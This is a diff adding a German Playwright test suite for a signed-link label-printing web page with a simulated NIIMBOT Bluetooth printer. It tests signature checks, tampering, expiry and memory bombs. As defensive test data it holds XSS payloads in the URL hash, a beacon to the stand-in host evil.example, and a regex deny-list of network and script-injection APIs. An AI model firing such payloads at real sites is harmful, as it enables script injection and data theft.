@@ -1,0 +1,99 @@
+"""Angriffs- und Funktionstests für die Druckseite. Aufruf: python3 tests/test_druck.py
+Benutzt einen eigenen Testschlüssel, der echte private Schlüssel liegt nur in der App des Besitzers.
+Benötigt: pip install playwright cryptography && playwright install chromium"""
+import base64, functools, hashlib, http.server, json, os, pathlib, random, re, shutil, struct, sys, tempfile, threading, time, zlib
+from cryptography.hazmat.primitives import hashes
+from cryptography.hazmat.primitives.asymmetric import ec
+from cryptography.hazmat.primitives.asymmetric.utils import decode_dss_signature
+from playwright.sync_api import sync_playwright
+SRC = pathlib.Path(__file__).parent.parent; W = pathlib.Path(tempfile.mkdtemp()) / 'x'; shutil.copytree(SRC, W, ignore=shutil.ignore_patterns('.git'))
+b64 = lambda b: base64.urlsafe_b64encode(b).rstrip(b'=').decode()
+KEY, FREMD = ec.generate_private_key(ec.SECP256R1()), ec.generate_private_key(ec.SECP256R1()); n = KEY.public_key().public_numbers(); pub = {k: b64(v.to_bytes(32, 'big')) for k, v in (('x', n.x), ('y', n.y))}
+s = (W / 'druck.js').read_text(); s, c = re.subn(r"x:'[\w-]{43}',y:'[\w-]{43}'", f"x:'{pub['x']}',y:'{pub['y']}'", s); assert c == 1; (W / 'druck.js').write_text(s)
+sri = lambda f: 'sha384-' + base64.b64encode(hashlib.sha384(f.read_bytes()).digest()).decode()
+h = (W / 'index.html').read_text()
+for f in ('druck.css', 'druck.js', 'vendor/niimbot.js'): assert sri(SRC / f) in h, 'Prüfsumme veraltet: ' + f
+(W / 'index.html').write_text(h.replace(sri(SRC / 'druck.js'), sri(W / 'druck.js')))
+class H(http.server.SimpleHTTPRequestHandler):
+    log = []
+    def log_message(self, *a): H.log.append(self.requestline)
+srv = http.server.ThreadingHTTPServer(('127.0.0.1', 0), functools.partial(H, directory=str(W))); threading.Thread(target=srv.serve_forever, daemon=True).start(); URL = f'http://127.0.0.1:{srv.server_port}/'
+ONE = 72 * 354; R = random.Random(1); bild = lambda: bytes(R.choice((0, 0, 0, 255, 170)) for _ in range(ONE))
+def pack(bits, ver=1, size=1, cnt=1, t=None): return bytes([ver, size, cnt]) + struct.pack('>I', int(time.time() if t is None else t)) + zlib.compress(bits)
+def sign(d, k=KEY):
+    r, s = decode_dss_signature(k.sign(d, ec.ECDSA(hashes.SHA256()))); return r.to_bytes(32, 'big') + s.to_bytes(32, 'big')
+def link(d, sig=None): return '#v1.' + b64(d) + '.' + b64(sig or sign(d))
+# Nachgebauter Drucker: antwortet wie ein B1 Pro und setzt die empfangenen Zeilen wieder zum Bild zusammen
+BT = """(()=>{const P=window.__p={cmds:[],pages:[],id:%d,dead:%s};let cur=null,done=0,nf=null;
+const say=(c,d)=>{let x=c^d.length;d.forEach(v=>x^=v);const u=new Uint8Array([0x55,0x55,c,d.length,...d,x,0xaa,0xaa]);setTimeout(()=>nf&&nf({target:{value:new DataView(u.buffer)}}),1)};
+const rx=u=>{let i=u[0]===3?1:0;while(i<u.length){const c=u[i+2],l=u[i+3],d=[...u.slice(i+4,i+4+l)];i+=l+7;P.cmds.push(c);
+ if(c===0xa5)say(0xb5,[0,0,0,0,0,0,0,0,0,0,0,3,2]);else if(c===0x40)say(0x48,[P.id>>8,P.id&255]);else if(c===0x21)say(0x31,[1]);else if(c===0x23)say(0x33,[1]);else if(c===0x01)say(0x02,[1]);
+ else if(c===0x13){P.size=[d[0]<<8|d[1],d[2]<<8|d[3]];cur=new Uint8Array(P.size[0]*P.size[1]/8);say(0x14,[1])}
+ else if(c===0x85){const r=d[0]<<8|d[1],n=d[5],b=d.slice(6);for(let k=0;k<n;k++)cur.set(b,(r+k)*b.length)}
+ else if(c===0xe3){if(P.dead)return;P.pages.push(btoa(String.fromCharCode(...cur)));done++;say(0xe4,[1])}else if(c===0xa3)say(0xb3,[done>>8,done&255,100,100]);else if(c===0xf3)say(0xf4,[1])}};
+const ch={properties:{writeWithoutResponse:true,write:true},startNotifications:async()=>{},addEventListener:(t,f)=>{nf=f},writeValueWithoutResponse:async v=>rx(new Uint8Array(v.buffer||v)),writeValue:async v=>rx(new Uint8Array(v.buffer||v)),writeValueWithResponse:async v=>rx(new Uint8Array(v.buffer||v))};
+const g={connected:false,connect:async()=>{g.connected=true;return {getPrimaryService:async()=>({getCharacteristic:async()=>ch})}},disconnect(){g.connected=false}};
+Object.defineProperty(navigator,'bluetooth',{value:{requestDevice:async q=>{P.asked=(P.asked||0)+1;P.q=q;if(P.deny)throw new DOMException('x','NotFoundError');return {name:'B1-TEST',gatt:g,addEventListener(){}}}}})})()"""
+class Page:
+    def __init__(s, b, h='', id=4097, dead='false'):
+        s.c = b.new_context(viewport=dict(width=390, height=800)); s.c.add_init_script("window.__pwn=0"); s.c.add_init_script(BT % (id, dead)); s.p = s.c.new_page(); s.req = []; s.err = []
+        s.p.on('request', lambda r: s.req.append(r.url)); s.p.on('pageerror', lambda e: s.err.append(str(e))); s.p.goto(URL + h); s.p.wait_for_timeout(250)
+    def msg(s): return s.p.inner_text('#msg')
+    def zu(s, was=''):
+        z = s.p.evaluate("[document.querySelectorAll('canvas').length,document.querySelector('#go').hidden,window.__pwn,window.__p.asked||0,location.href]"); assert z == [0, True, 0, 0, URL], (was, z); return s.msg()
+    def druck(s, ms=1500): s.p.click('#go'); s.p.wait_for_timeout(ms); return s.msg()
+tests, res = [], []
+def test(n): return lambda f: tests.append((n, f))
+@test('Aufbau: keine Eingabefelder, kein Netz, kein Speicher, nur eigene Dateien')
+def t(b):
+    P = Page(b, link(pack(bild()))); assert P.p.evaluate("document.querySelectorAll('input,textarea,select,form,iframe,[contenteditable],a').length") == 0; assert all(u.startswith(URL) for u in P.req) and len(P.req) <= 7, P.req
+    assert P.p.evaluate("[localStorage.length,sessionStorage.length,document.cookie]") == [0, 0, '']; assert P.p.evaluate('location.href') == URL and not any('v1.' in x for x in H.log)
+    for f in ('druck.js', 'vendor/niimbot.js', 'index.html'):
+        c = re.sub(r'/\*.*?\*/|^\s*(//|\*).*$|//[^\'"\n]*$', '', (W / f).read_text(), flags=re.S | re.M); assert not re.search(r'fetch\(|XMLHttpRequest|WebSocket|EventSource|sendBeacon|innerHTML|outerHTML|insertAdjacent|document\.write|\beval\(|new Function|postMessage|localStorage|importScripts|WebTransport|RTCPeer', c), f
+@test('Echtes Etikett: angezeigt, gedruckt, Bildpunkte kommen unverändert beim Drucker an')
+def t(b):
+    x = bild(); P = Page(b, link(pack(x))); assert P.p.locator('canvas').count() == 1 and not P.p.evaluate('__p.asked||0'); m = P.druck(); assert 'Fertig' in m, m; q = P.p.evaluate('__p'); assert [base64.b64decode(v) for v in q['pages']] == [x] and q['size'] == [354, 576] and q['q']['filters'] == [{'namePrefix': 'B1'}], q['size']; assert not P.err, P.err
+@test('Stapel: drei verschiedene Etiketten in richtiger Reihenfolge, Format 40 × 30')
+def t(b):
+    x = [bild() for _ in range(3)]; P = Page(b, link(pack(b''.join(x), cnt=3))); assert '3 Etiketten' in P.p.inner_text('#go'); assert 'Fertig' in P.druck(4000), P.msg(); assert [base64.b64decode(v) for v in P.p.evaluate('__p.pages')] == x
+    y = bytes(R.randrange(256) for _ in range(59 * 354)); P = Page(b, link(pack(y, size=2))); assert 'Fertig' in P.druck(3000), P.msg(); assert base64.b64decode(P.p.evaluate('__p.pages')[0]) == y
+@test('Fremde Unterschrift und unterschriebene fremde Daten werden abgelehnt')
+def t(b):
+    d = pack(bild()); assert 'Abgelehnt' in Page(b, link(d, sign(d, FREMD))).zu(); assert 'Abgelehnt' in Page(b, link(d, sign(pack(bild())))).zu(); assert 'Abgelehnt' in Page(b, link(d, bytes(64))).zu(); assert 'Abgelehnt' in Page(b, link(d, b'\xff' * 64)).zu()
+@test('Jede Veränderung eines echten Links fällt auf (120 Stellen)')
+def t(b):
+    P = Page(b); d = pack(bild()); g = link(d); sig = sign(d)
+    for i in list(range(8)) + [R.randrange(len(d)) for _ in range(72)]:
+        m = bytearray(d); m[i] ^= 1 << R.randrange(8); P.p.evaluate('h=>{location.hash=h}', link(bytes(m), sig)); P.p.wait_for_timeout(25); assert 'Abgelehnt' in P.zu(i)
+    for i in range(40):
+        m = bytearray(sig); m[R.randrange(64)] ^= 1 << R.randrange(8); P.p.evaluate('h=>{location.hash=h}', link(d, bytes(m))); P.p.wait_for_timeout(25); assert 'Abgelehnt' in P.zu(i)
+    P.p.evaluate('h=>{location.hash=h}', g); P.p.wait_for_timeout(150); assert P.p.locator('canvas').count() == 1
+@test('Eingeschleuster Text, HTML und Skripte in der Adresse bewirken nichts')
+def t(b):
+    for h in ('#<img src=x onerror=window.__pwn=1>', '#javascript:window.__pwn=1', '#v1.<script>window.__pwn=1</script>.' + 'A' * 86, '#v1.__proto__.constructor', '#v1.' + 'A' * 40 + '.' + 'A' * 86, '#v2' + link(pack(bild()))[3:], '#' + 'A' * 300000, '#v1..', '#%00%ff', '#v1.' + 'A' * 17 + '.' + '_' * 86, link(pack(bild())) + '&x=1'): assert 'Abgelehnt' in Page(b, h).zu(h[:40])
+    P = Page(b, '?label=<script>window.__pwn=1</script>&name=x'); assert P.p.evaluate("[document.querySelectorAll('canvas').length,window.__pwn]") == [0, 0]
+@test('Auch mit gültiger Unterschrift: abgelaufen, falsches Format, falsche Menge, Speicherbombe')
+def t(b):
+    x = bild(); now = time.time(); assert 'abgelaufen' in Page(b, link(pack(x, t=now - 25 * 3600))).zu() and 'abgelaufen' in Page(b, link(pack(x, t=now + 3600))).zu()
+    for d in (pack(x, ver=2), pack(x, size=0), pack(x, size=3), pack(x, size=255), pack(x, cnt=0), pack(x * 11, cnt=11), pack(x, cnt=2), pack(x[:-1]), pack(x + b'\0'), pack(bytes(100_000_000)), pack(x)[:-20], pack(x)[:7] + b'kein zlib', pack(x)[:12]): assert 'Abgelehnt' in Page(b, link(d)).zu(d[:3])
+@test('Schutzregel des Browsers: eingeschleuste Skripte, HTML und Datenversand sind blockiert')
+def t(b):
+    P = Page(b, link(pack(bild()))); fort = []; P.p.route('https://evil.example/**', lambda r: (fort.append(1), r.abort())); k = len(H.log); r = P.p.evaluate("""async()=>{const o=[];const s=document.createElement('script');try{s.textContent='window.__pwn=1'}catch(e){o.push('skript')}document.body.append(s);try{document.body.insertAdjacentHTML('beforeend','<img src=x onerror="window.__pwn=1">')}catch(e){o.push('html')}
+      try{await fetch('/x')}catch(e){o.push('fetch')}await new Promise(r=>setTimeout(()=>{try{(0,eval)('window.__pwn=1')}catch(e){o.push('eval')}r()},0));new Image().src='https://evil.example/?d=1';return o}"""); P.p.wait_for_timeout(200); assert set(r) == {'skript', 'html', 'fetch', 'eval'}, r; assert P.p.evaluate('window.__pwn') == 0 and len(H.log) == k; assert not fort, fort
+@test('In fremde Seiten eingebettet: zeigt und druckt nichts')
+def t(b):
+    c = b.new_context(); p = c.new_page(); p.set_content(f'<iframe src="{URL}{link(pack(bild()))}" width=400 height=600></iframe>'); p.wait_for_timeout(500); f = p.frames[1]; assert f.evaluate("[document.querySelectorAll('canvas').length,document.querySelector('#go').hidden]") == [0, True]
+@test('Drucker: ohne Tipp keine Verbindung, falsches Modell und Abbruch drucken nicht, Fehler werden gemeldet')
+def t(b):
+    P = Page(b, link(pack(bild()))); P.p.wait_for_timeout(500); assert not P.p.evaluate('__p.asked||0'); P.p.evaluate('__p.deny=1'); assert 'Kein Drucker' in P.druck(300) and not P.p.evaluate('__p.cmds.length') and P.p.is_enabled('#go')
+    P = Page(b, link(pack(bild())), id=4096); m = P.druck(); assert 'kein NIIMBOT B1 Pro' in m and 1 not in P.p.evaluate('__p.cmds'), (m, P.p.evaluate('__p.cmds'))
+    P = Page(b, link(pack(bild())), dead='true'); P.p.evaluate('Niimbot.PAGE_ACK_MS=300'); assert 'nicht bestätigt' in P.druck(3500), P.msg()
+if __name__ == '__main__':
+    with sync_playwright() as p:
+        b = p.chromium.launch()
+        for n, f in tests:
+            try: f(b); r = 'OK    '
+            except Exception as e: r = 'FEHLER'; n += '  → ' + str(e)[:300].replace('\n', ' ')
+            res.append(r); print(r, n, flush=True)
+        b.close()
+    k = sum(r != 'OK    ' for r in res); print(f'\n{len(res) - k} von {len(res)} bestanden'); sys.exit(bool(k))
